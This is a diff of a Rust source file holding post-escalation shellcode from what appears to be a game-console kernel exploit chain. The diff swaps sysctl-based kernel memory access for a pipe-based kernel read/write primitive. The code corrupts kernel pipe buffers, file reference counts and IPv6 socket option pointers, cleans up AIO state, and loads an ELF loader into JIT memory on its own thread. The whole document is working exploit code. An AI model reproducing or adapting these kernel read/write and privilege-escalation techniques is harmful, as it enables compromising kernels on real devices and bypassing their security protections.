@@ -1,13 +1,36 @@
-//! Post-escalation shellcode: direct elfldr load, no kexp.
+//! Post-escalation shellcode: pipe R/W, no sysctl.
 //!
-//! Rust port of post_esc_nkexp.c. Runs after relapse grants sysctl-based
-//! kernel R/W. Creates crossed pipes, cleans up AIO state, parses elfldr.elf
-//! into a JIT page, sets up IPv6 socket R/W for elfldr, and calls elfldr's
-//! entry directly.
+//! Receives already-crossed pipes from ROP stages. Uses pipe-based kernel
+//! R/W for all kernel access. Sysctl OIDs are restored before this
+//! shellcode runs.
+//!
+//! Args layout (byte offsets from args pointer):
+//!   +0x00: fn_read             +0x08: fn_write
+//!   +0x10: fn_pipe2            +0x18: fn_aio_cancel
+//!   +0x20: fn_close            +0x28: fn_memcpy
+//!   +0x30: fn_socket           +0x38: fn_setsockopt
+//!   +0x40: fn_jitshm_create    +0x48: fn_mmap
+//!   +0x50: fn_pthread_create   +0x58: fn_pthread_join
+//!   +0x60: fn_dlsym (void*)    +0x68: kernel_data_base
+//!   +0x70: master_rd (i32)     +0x74: master_wr (i32)
+//!   +0x78: victim_rd (i32)     +0x7C: victim_wr (i32)
+//!   +0x80: fd_ptr (u64)        +0x88: fproc (u64)
+//!   +0x90: aio_off (u32)       +0x94: w_off (u32)
+//!   +0x98: elfldr_staging (u64) +0xA0: elfldr_size (u32)
+//!   +0xA8: fn_ioctl            +0xB0: nids (u32)   +0xB4: nfds (u32)
+//!   +0xB8: data[] — cleanup_ids[nids], cleanup_fds[nfds], then output
+//!
+//! Output (at end of data[]):
+//!   +0x00: zeroed (i32)      +0x04: aio_cancel_rv (i32)
+//!   +0x08: fds_closed (i32)  +0x0C: elfldr_rv (i32)
+//!   +0x10: status (i32)      +0x14: thread_handle_lo (i32)
+//!   +0x18: diag_pktinfo_readback (u64)
+//!   +0x20: diag_pktinfo_expected (u64)
 
 use core::ptr;
 
-type SysctlFn = unsafe extern "C" fn(*const i32, u32, *mut u8, *mut u64, *const u8, u64) -> i32;
+type ReadFn = unsafe extern "C" fn(i32, *mut u8, u64) -> i64;
+type WriteFn = unsafe extern "C" fn(i32, *const u8, u64) -> i64;
 type Pipe2Fn = unsafe extern "C" fn(*mut i32, i32) -> i32;
 type CloseFn = unsafe extern "C" fn(i32) -> i32;
 type AioCancelFn = unsafe extern "C" fn(*mut u32, i32, *mut u32) -> i32;
@@ -16,7 +39,7 @@ type SocketFn = unsafe extern "C" fn(i32, i32, i32) -> i32;
 type SetsockoptFn = unsafe extern "C" fn(i32, i32, i32, *const u8, i32) -> i32;
 type JitshmFn = unsafe extern "C" fn(*const u8, u64, i32) -> i32;
 type MmapFn = unsafe extern "C" fn(*mut u8, u64, i32, i32, i32, u64) -> *mut u8;
-type PthreadCreateFn = unsafe extern "C" fn(*mut u64, *mut u8, *mut u8, *mut u8) -> i32;
+type PthreadCreateFn = unsafe extern "C" fn(*mut u64, *mut u8, *mut u8, *mut u8, *const u8) -> i32;
 type PthreadJoinFn = unsafe extern "C" fn(u64, *mut *mut u8) -> i32;
 
 const FDS: u64 = 0x30;
@@ -39,7 +62,7 @@ struct ElfldrArgs {
     payloadout: *mut i32,
 }
 
-// ELF64 structure byte offsets (avoids packed struct field references)
+// ELF64 structure byte offsets
 mod elf {
     pub const EH_ENTRY: usize = 0x18;
     pub const EH_PHOFF: usize = 0x20;
@@ -73,94 +96,62 @@ unsafe fn wr<T>(base: *mut u8, off: usize, val: T) {
     ptr::write_unaligned(base.add(off) as *mut T, val);
 }
 
-/// Sysctl-based kernel R/W context — bundles the common parameters so each
-/// call doesn't pass 7 args.
-struct SysctlRw {
-    f: SysctlFn,
-    mw: *const i32,
-    wl: u32,
-    mr: *const i32,
-    rl: u32,
-    mo: *const i32,
-    ol: u32,
+// ── Pipe-based kernel R/W ──
+
+#[repr(C)]
+struct PipeBuf {
+    cnt: u32,
+    r#in: u32,
+    out: u32,
+    size: u32,
+    buffer: u64,
 }
 
-impl SysctlRw {
-    unsafe fn sethi(&self, h: u32, chi: &mut u32) {
-        if h == *chi {
-            return;
+struct PipeRw {
+    rfn: ReadFn,
+    wfn: WriteFn,
+    mrd: i32,
+    mwr: i32,
+    vrd: i32,
+    vwr: i32,
+}
+
+impl PipeRw {
+    unsafe fn flush(&self, c: *mut PipeBuf) -> bool {
+        if (self.wfn)(self.mwr, c as *const u8, 24) != 24 {
+            return false;
         }
-        let mut v = h;
-        (self.f)(
-            self.mo,
-            self.ol,
-            ptr::null_mut(),
-            ptr::null_mut(),
-            &mut v as *mut u32 as *const u8,
-            4,
-        );
-        *chi = h;
+        if (self.rfn)(self.mrd, c as *mut u8, 24) != 24 {
+            return false;
+        }
+        true
     }
 
-    unsafe fn kr32(&self, lo: u32) -> u32 {
-        let mut v = lo;
-        (self.f)(
-            self.mw,
-            self.wl,
-            ptr::null_mut(),
-            ptr::null_mut(),
-            &mut v as *mut u32 as *const u8,
-            4,
-        );
-        let mut out: u32 = 0;
-        let mut len: u64 = 4;
-        (self.f)(
-            self.mr,
-            self.rl,
-            &mut out as *mut u32 as *mut u8,
-            &mut len,
-            ptr::null(),
-            0,
-        );
-        out
+    unsafe fn kr64(&self, addr: u64) -> u64 {
+        let mut c = PipeBuf { cnt: 8, r#in: 0, out: 0, size: PAGE_SIZE as u32, buffer: addr };
+        let mut val: u64 = 0;
+        if !self.flush(&mut c) { return 0; }
+        (self.rfn)(self.vrd, &mut val as *mut u64 as *mut u8, 8);
+        val
     }
 
-    unsafe fn kr64(&self, addr: u64, chi: &mut u32) -> u64 {
-        self.sethi((addr >> 32) as u32, chi);
-        let lo = self.kr32(addr as u32);
-        let hi = self.kr32((addr + 4) as u32);
-        lo as u64 | ((hi as u64) << 32)
+    unsafe fn kr32(&self, addr: u64) -> u32 {
+        let mut c = PipeBuf { cnt: 4, r#in: 0, out: 0, size: PAGE_SIZE as u32, buffer: addr };
+        let mut val: u32 = 0;
+        if !self.flush(&mut c) { return 0; }
+        (self.rfn)(self.vrd, &mut val as *mut u32 as *mut u8, 4);
+        val
     }
 
-    unsafe fn kw32(&self, addr: u64, value: u32, chi: &mut u32) {
-        self.sethi((addr >> 32) as u32, chi);
-        let mut lo = addr as u32;
-        (self.f)(
-            self.mw,
-            self.wl,
-            ptr::null_mut(),
-            ptr::null_mut(),
-            &mut lo as *mut u32 as *const u8,
-            4,
-        );
-        let mut val = value;
-        (self.f)(
-            self.mr,
-            self.rl,
-            ptr::null_mut(),
-            ptr::null_mut(),
-            &mut val as *mut u32 as *const u8,
-            4,
-        );
-    }
-
-    unsafe fn kw64(&self, addr: u64, value: u64, chi: &mut u32) {
-        self.kw32(addr, value as u32, chi);
-        self.kw32(addr + 4, (value >> 32) as u32, chi);
+    unsafe fn kw32(&self, addr: u64, val: u32) {
+        let mut c = PipeBuf { cnt: 4, r#in: 0, out: 0, size: PAGE_SIZE as u32, buffer: addr };
+        if !self.flush(&mut c) { return; }
+        let mut v = val;
+        (self.wfn)(self.vwr, &mut v as *mut u32 as *const u8, 4);
     }
 }
 
-// ELF loader
+// ── ELF loader ──
 
 unsafe fn load_elfldr_elf(
     elf_ptr: *mut u8,
@@ -182,18 +173,12 @@ unsafe fn load_elfldr_elf(
     for i in 0..phnum as usize {
         let p = e.add(phoff as usize + i * elf::PH_SIZE);
         let ptype: u32 = rd(p, elf::PH_TYPE);
-        if ptype != 1 {
-            continue;
-        }
+        if ptype != 1 { continue; }
         let vaddr: u64 = rd(p, elf::PH_VADDR);
         let memsz: u64 = rd(p, elf::PH_MEMSZ);
-        if vaddr < min_va {
-            min_va = vaddr;
-        }
+        if vaddr < min_va { min_va = vaddr; }
         let end = vaddr + memsz;
-        if end > max_va {
-            max_va = end;
-        }
+        if end > max_va { max_va = end; }
     }
     min_va &= !(PAGE_SIZE - 1);
     max_va = (max_va + PAGE_SIZE - 1) & !(PAGE_SIZE - 1);
@@ -201,21 +186,15 @@ unsafe fn load_elfldr_elf(
 
     let empty: u8 = 0;
     let jit_fd = jitshm_create(&empty, total, 7);
-    if jit_fd < 0 {
-        return 0;
-    }
+    if jit_fd < 0 { return 0; }
     let jit_base = mmap_fn(ptr::null_mut(), total, 7, 1, jit_fd, 0) as u64;
-    if jit_base == 0 || jit_base == u64::MAX {
-        return 0;
-    }
+    if jit_base == 0 || jit_base == u64::MAX { return 0; }
 
     for i in 0..phnum as usize {
         let p = e.add(phoff as usize + i * elf::PH_SIZE);
         let ptype: u32 = rd(p, elf::PH_TYPE);
         let filesz: u64 = rd(p, elf::PH_FILESZ);
-        if ptype != 1 || filesz == 0 {
-            continue;
-        }
+        if ptype != 1 || filesz == 0 { continue; }
         let vaddr: u64 = rd(p, elf::PH_VADDR);
         let offset: u64 = rd(p, elf::PH_OFFSET);
         mcpy(
@@ -228,9 +207,7 @@ unsafe fn load_elfldr_elf(
     for i in 0..shnum as usize {
         let s = e.add(shoff as usize + i * elf::SH_SIZE_STRIDE);
         let stype: u32 = rd(s, elf::SH_TYPE);
-        if stype != 4 {
-            continue;
-        }
+        if stype != 4 { continue; }
         let s_offset: u64 = rd(s, elf::SH_OFFSET);
         let s_size: u64 = rd(s, elf::SH_SIZE);
         let cnt = s_size / elf::RE_SIZE as u64;
@@ -250,146 +227,70 @@ unsafe fn load_elfldr_elf(
     jit_base
 }
 
-/// Post-escalation mega shellcode entry point.
-///
-/// # Safety
-///
-/// `args` must point to a valid mega3 args struct with the layout documented
-/// in post_esc_nkexp.c. All function pointers in the struct must be valid.
+// ── Main entry ──
+
 #[no_mangle]
 pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
     let a = args;
 
-    let rw = SysctlRw {
-        f: rd(a, 0x00),
-        mw: a.add(0x20) as *const i32,
-        wl: rd(a, 0x50),
-        mr: a.add(0x30) as *const i32,
-        rl: rd(a, 0x54),
-        mo: a.add(0x40) as *const i32,
-        ol: rd(a, 0x58),
-    };
-    let p2: Pipe2Fn = rd(a, 0x08);
-    let cl: CloseFn = rd(a, 0x10);
+    let rfn: ReadFn = rd(a, 0x00);
+    let wfn: WriteFn = rd(a, 0x08);
+    let p2: Pipe2Fn = rd(a, 0x10);
     let ac: AioCancelFn = rd(a, 0x18);
-    let fdp: u64 = rd(a, 0x60);
-    let fproc: u64 = rd(a, 0x68);
-    let aio_off: u32 = rd(a, 0x70);
-    let w_off: u32 = rd(a, 0x74);
-    let okind: u32 = rd(a, 0x78);
-    let nids: u32 = rd(a, 0xC8);
-    let nfds: u32 = rd(a, 0xCC);
-
-    let mcpy: MemcpyFn = rd(a, 0xD0);
-    let elfldr_staging: *mut u8 = rd::<u64>(a, 0xD8) as *mut u8;
-    let elfldr_size: u32 = rd(a, 0xE0);
-    let jitshm_create: JitshmFn = rd(a, 0xE8);
-    let mmap_fn: MmapFn = rd(a, 0xF0);
-    let kernel_data_base: u64 = rd(a, 0xF8);
-    let fn_dlsym: *mut u8 = rd::<u64>(a, 0x100) as *mut u8;
-    let lk_socket: SocketFn = rd(a, 0x148);
-    let lk_setsockopt: SetsockoptFn = rd(a, 0x150);
-    let pt_create: PthreadCreateFn = rd(a, 0x158);
-    let pt_join: PthreadJoinFn = rd(a, 0x160);
-    let ucred_addr: u64 = rd(a, 0x108);
-    let orig_ucred = a.add(0x110) as *const u32;
-
-    let ids = a.add(0x168) as *mut u32;
+    let cl: CloseFn = rd(a, 0x20);
+    let mrd: i32 = rd(a, 0x70);
+    let mwr: i32 = rd(a, 0x74);
+    let vrd: i32 = rd(a, 0x78);
+    let vwr: i32 = rd(a, 0x7C);
+    let fproc: u64 = rd(a, 0x88);
+    let aio_off: u32 = rd(a, 0x90);
+    let w_off: u32 = rd(a, 0x94);
+    let nids: u32 = rd(a, 0xB0);
+    let nfds: u32 = rd(a, 0xB4);
+    let ids = a.add(0xB8) as *mut u32;
     let fds_arr = ids.add(nids as usize);
     let out = fds_arr.add(nfds as usize) as *mut u8;
 
-    let mut chi_val: u32 = 0xFFFFFFFF;
-    let chi = &mut chi_val;
-    wr::<i32>(out, 0x30, -1);
+    let rw = PipeRw { rfn, wfn, mrd, mwr, vrd, vwr };
 
-    // ── Create + cross pipes ──
-    let mut mp = [0i32; 2];
-    let mut vp = [0i32; 2];
-    if p2(mp.as_mut_ptr(), 0) != 0 {
-        return -1;
-    }
-    if p2(vp.as_mut_ptr(), 0) != 0 {
-        return -2;
-    }
-    wr::<i32>(out, 0x00, mp[0]);
-    wr::<i32>(out, 0x04, mp[1]);
-    wr::<i32>(out, 0x08, vp[0]);
-    wr::<i32>(out, 0x0C, vp[1]);
+    wr::<i32>(out, 0x10, -1);
 
-    let fdt = rw.kr64(fdp, chi);
-    let ofiles = fdt + 8;
-    let mfp = rw.kr64(ofiles + mp[0] as u64 * FDS, chi);
-    let mfd = rw.kr64(mfp, chi);
-    let vfp = rw.kr64(ofiles + vp[0] as u64 * FDS, chi);
-    let vfd = rw.kr64(vfp, chi);
-    wr::<u64>(out, 0x10, mfd);
-    wr::<u64>(out, 0x18, vfd);
-    rw.kw32(mfd + 0x10, vfd as u32, chi);
-    rw.kw32(mfd + 0x14, (vfd >> 32) as u32, chi);
-
-    let pf = [mp[0], mp[1], vp[0], vp[1]];
-    for &fd in &pf {
-        let fp = rw.kr64(ofiles + fd as u64 * FDS, chi);
-        rw.sethi(((fp + 0x28) >> 32) as u32, chi);
-        let cnt = rw.kr32((fp + 0x28) as u32);
-        rw.kw32(fp + 0x28, cnt + 1, chi);
-    }
-
-    // ── AIO waiter cleanup ──
-    let at = rw.kr64(fproc + aio_off as u64, chi);
+    // ── AIO waiter cleanup (pipe R/W) ──
+    let at = rw.kr64(fproc + aio_off as u64);
     let mut zeroed: i32 = 0;
     for i in 0..nids {
         let aid = *ids.add(i as usize);
-        let bk = rw.kr64(at + ((aid % 0x2000) / 0x80) as u64 * 8, chi);
-        if bk == 0 {
-            continue;
-        }
-        let en = rw.kr64(bk + (aid % 0x80) as u64 * 0x30 + 0x10, chi);
-        if en == 0 {
-            continue;
-        }
-        let ba = rw.kr64(en + 0x10, chi);
-        if ba == 0 {
-            continue;
-        }
-        let w = rw.kr64(ba + w_off as u64, chi);
+        let bk = rw.kr64(at + ((aid % 0x2000) / 0x80) as u64 * 8);
+        if bk == 0 { continue; }
+        let en = rw.kr64(bk + (aid % 0x80) as u64 * 0x30 + 0x10);
+        if en == 0 { continue; }
+        let ba = rw.kr64(en + 0x10);
+        if ba == 0 { continue; }
+        let w = rw.kr64(ba + w_off as u64);
         if w != 0 {
-            rw.kw32(ba + w_off as u64, 0, chi);
-            rw.kw32(ba + w_off as u64 + 4, 0, chi);
+            rw.kw32(ba + w_off as u64, 0);
+            rw.kw32(ba + w_off as u64 + 4, 0);
             zeroed += 1;
         }
     }
-    wr::<i32>(out, 0x20, zeroed);
-    wr::<i32>(out, 0x24, ac(ids, nids as i32, ids));
+    wr::<i32>(out, 0x00, zeroed);
+    wr::<i32>(out, 0x04, ac(ids, nids as i32, ids));
     let mut closed: i32 = 0;
     for i in 0..nfds {
         cl(*fds_arr.add(i as usize) as i32);
         closed += 1;
     }
-    wr::<i32>(out, 0x28, closed);
-
-    // ── Create JIT page + load elfldr ELF ──
-    let mut entry_addr: u64 = 0;
-    if load_elfldr_elf(
-        elfldr_staging,
-        elfldr_size,
-        jitshm_create,
-        mmap_fn,
-        mcpy,
-        &mut entry_addr,
-    ) == 0
-    {
-        wr::<i32>(out, 0x30, -10);
-        return -10;
-    }
+    wr::<i32>(out, 0x08, closed);
 
     // ── IPv6 socket R/W pair for elfldr ──
+    let lk_socket: SocketFn = rd(a, 0x30);
+    let lk_setsockopt: SetsockoptFn = rd(a, 0x38);
     let mut rwpair = [0i32; 2];
     let mut rwpipe = [0i32; 2];
 
     rwpair[0] = lk_socket(AF_INET6, SOCK_DGRAM, 0);
     if rwpair[0] < 0 {
-        wr::<i32>(out, 0x30, -20);
+        wr::<i32>(out, 0x10, -20);
         return -20;
     }
 
@@ -400,14 +301,14 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
     let cmsg_p = core::ptr::addr_of!(cmsg) as *const u8;
     let sr = lk_setsockopt(rwpair[0], IPPROTO_IPV6, IPV6_2292PKTOPTIONS, cmsg_p, 24);
     if sr != 0 {
-        wr::<i32>(out, 0x2C, sr);
-        wr::<i32>(out, 0x30, -22);
+        wr::<i32>(out, 0x0C, sr);
+        wr::<i32>(out, 0x10, -22);
         return -22;
     }
 
     rwpair[1] = lk_socket(AF_INET6, SOCK_DGRAM, 0);
     if rwpair[1] < 0 {
-        wr::<i32>(out, 0x30, -21);
+        wr::<i32>(out, 0x10, -21);
         return -21;
     }
 
@@ -415,45 +316,79 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
     let pktinfo_p = core::ptr::addr_of!(pktinfo) as *const u8;
     let sr = lk_setsockopt(rwpair[1], IPPROTO_IPV6, IPV6_PKTINFO, pktinfo_p, 20);
     if sr != 0 {
-        wr::<i32>(out, 0x2C, sr);
-        wr::<i32>(out, 0x30, -23);
+        wr::<i32>(out, 0x0C, sr);
+        wr::<i32>(out, 0x10, -23);
         return -23;
     }
 
     if p2(rwpipe.as_mut_ptr(), 0) != 0 {
-        wr::<i32>(out, 0x30, -24);
+        wr::<i32>(out, 0x10, -24);
         return -24;
     }
 
-    // fhold on rwpair sockets
+    // Re-derive ofiles from fd_ptr via pipe R/W (fd table may have
+    // been reallocated after the AIO fd close above)
+    let fd_ptr: u64 = rd(a, 0x80);
+    let fdt = rw.kr64(fd_ptr);
+    let ofiles = fdt + 8;
+
+    // ── fhold rwpair sockets (pipe R/W) ──
     for &fd in &rwpair {
-        let fp = rw.kr64(ofiles + fd as u64 * FDS, chi);
-        rw.sethi(((fp + 0x28) >> 32) as u32, chi);
-        let cnt = rw.kr32((fp + 0x28) as u32);
-        rw.kw32(fp + 0x28, cnt + 1, chi);
+        let fp = rw.kr64(ofiles + fd as u64 * FDS);
+        let cnt = rw.kr32(fp + 0x28);
+        rw.kw32(fp + 0x28, cnt + 1);
     }
 
-    // ── Overlap pktinfo pointers ──
+    // ── Overlap pktinfo pointers (pipe R/W) ──
     let mut master_opts: u64 = 0;
     let mut victim_opts: u64 = 0;
     for (idx, &fd) in rwpair.iter().enumerate() {
-        let fp = rw.kr64(ofiles + fd as u64 * FDS, chi);
-        let so = rw.kr64(fp, chi);
-        let pcb = rw.kr64(so + 0x18, chi);
-        let opts = rw.kr64(pcb + 0x120, chi);
-        if idx == 0 {
-            master_opts = opts;
-        } else {
-            victim_opts = opts;
-        }
+        let fp = rw.kr64(ofiles + fd as u64 * FDS);
+        let so = rw.kr64(fp);
+        let pcb = rw.kr64(so + 0x18);
+        let opts = rw.kr64(pcb + 0x120);
+        if idx == 0 { master_opts = opts; } else { victim_opts = opts; }
     }
-    rw.kw64(master_opts + 0x10, victim_opts + 0x10, chi);
-    rw.kw32(master_opts + 0xC0, 0x13370000, chi);
+    rw.kw32(master_opts + 0x10, (victim_opts + 0x10) as u32);
+    rw.kw32(master_opts + 0x14, ((victim_opts + 0x10) >> 32) as u32);
+    rw.kw32(master_opts + 0xC0, 0x13370000);
 
-    let rpipe_fp = rw.kr64(ofiles + rwpipe[0] as u64 * FDS, chi);
-    let rpipe_f_data = rw.kr64(rpipe_fp, chi);
+    // Verify pktinfo overlap
+    let check_pkt = rw.kr64(master_opts + 0x10);
+    let check_magic = rw.kr32(master_opts + 0xC0);
+    wr::<u64>(out, 0x18, check_pkt);
+    wr::<u64>(out, 0x20, victim_opts + 0x10);
+    if check_pkt != victim_opts + 0x10 {
+        wr::<i32>(out, 0x10, -50);
+        return -50;
+    }
+    if check_magic != 0x13370000 {
+        wr::<i32>(out, 0x10, -51);
+        return -51;
+    }
 
-    // ── Spawn elfldr on its own thread ──
+    let rpipe_fp = rw.kr64(ofiles + rwpipe[0] as u64 * FDS);
+    let rpipe_f_data = rw.kr64(rpipe_fp);
+
+    // ── JIT + load elfldr ELF ──
+    let mcpy: MemcpyFn = rd(a, 0x28);
+    let jitshm_create: JitshmFn = rd(a, 0x40);
+    let mmap_fn: MmapFn = rd(a, 0x48);
+    let elfldr_staging: *mut u8 = rd::<u64>(a, 0x98) as *mut u8;
+    let elfldr_size: u32 = rd(a, 0xA0);
+
+    let mut entry_addr: u64 = 0;
+    if load_elfldr_elf(elfldr_staging, elfldr_size, jitshm_create, mmap_fn, mcpy, &mut entry_addr) == 0 {
+        wr::<i32>(out, 0x10, -10);
+        return -10;
+    }
+
+    // ── Spawn elfldr + join ──
+    let pt_create: PthreadCreateFn = rd(a, 0x50);
+    let pt_join: PthreadJoinFn = rd(a, 0x58);
+    let fn_dlsym: *mut u8 = rd::<u64>(a, 0x60) as *mut u8;
+    let kernel_data_base: u64 = rd(a, 0x68);
+
     let mut payloadout: i32 = 0;
     let mut elfldr_args = ElfldrArgs {
         dlsym: fn_dlsym,
@@ -469,57 +404,19 @@ pub unsafe extern "C" fn mega3(args: *mut u8) -> i32 {
         ptr::null_mut(),
         entry_addr as *mut u8,
         &mut elfldr_args as *mut ElfldrArgs as *mut u8,
+        ptr::null(),
     );
     if pcr != 0 {
-        wr::<i32>(out, 0x2C, pcr);
-        wr::<i32>(out, 0x30, -30);
+        wr::<i32>(out, 0x0C, pcr);
+        wr::<i32>(out, 0x10, -30);
         return -30;
     }
 
-    // ── Restore ucred while elfldr runs on its thread ──
-    kw32_ucred(&rw, ucred_addr, orig_ucred, chi);
+    let mut thread_rv: *mut u8 = ptr::null_mut();
+    pt_join(thread_handle, &mut thread_rv);
+    wr::<i32>(out, 0x0C, thread_rv as i32);
+    wr::<i32>(out, 0x14, (thread_handle & 0xFFFFFFFF) as i32);
 
-    // ── OID restore (kills sysctl R/W) ──
-    let ck: u64 = rd(a, 0x80);
-    let ca: u64 = rd(a, 0x88);
-    let sc = a.add(0x90) as *const u32;
-    let bk2: u64 = rd(a, 0x98);
-    let ba2: u64 = rd(a, 0xA0);
-    let sb = a.add(0xA8) as *const u32;
-    let ak: u64 = rd(a, 0xB0);
-    let aa: u64 = rd(a, 0xB8);
-    let sa = a.add(0xC0) as *const u32;
-
-    rw.sethi((ck >> 32) as u32, chi);
-    rw.kw32(ck, okind, chi);
-    rw.kw32(ca, *sc.add(0), chi);
-    rw.kw32(ca + 4, *sc.add(1), chi);
-    rw.kw32(ck - 0x1C + 0x58, 0, chi);
-    rw.kw32(ck - 0x1C + 0x5C, 0, chi);
-    rw.kw32(bk2, okind, chi);
-    rw.kw32(ba2, *sb.add(0), chi);
-    rw.kw32(ba2 + 4, *sb.add(1), chi);
-    rw.kw32(bk2 - 0x1C + 0x58, 0, chi);
-    rw.kw32(bk2 - 0x1C + 0x5C, 0, chi);
-    rw.kw32(ak, okind, chi);
-    rw.kw32(aa, *sa.add(0), chi);
-    rw.kw32(aa + 4, *sa.add(1), chi);
-    rw.kw32(ak - 0x1C + 0x5C, 0, chi);
-
-    // ── Wait for elfldr thread ──
-    pt_join(thread_handle, ptr::null_mut());
-    wr::<i32>(out, 0x2C, payloadout);
-    wr::<i32>(out, 0x34, (thread_handle & 0xFFFFFFFF) as i32);
-
-    wr::<i32>(out, 0x30, 0);
+    wr::<i32>(out, 0x10, 0);
     0
-}
-
-unsafe fn kw32_ucred(rw: &SysctlRw, ucred_addr: u64, orig: *const u32, chi: &mut u32) {
-    const OFFSETS: [u64; 13] = [
-        0x04, 0x08, 0x0C, 0x10, 0x14, 0x18, 0x68, 0x6C, 0x60, 0x64, 0x30, 0x34, 0x80,
-    ];
-    for (i, &off) in OFFSETS.iter().enumerate() {
-        rw.kw32(ucred_addr + off, *orig.add(i), chi);
-    }
 }
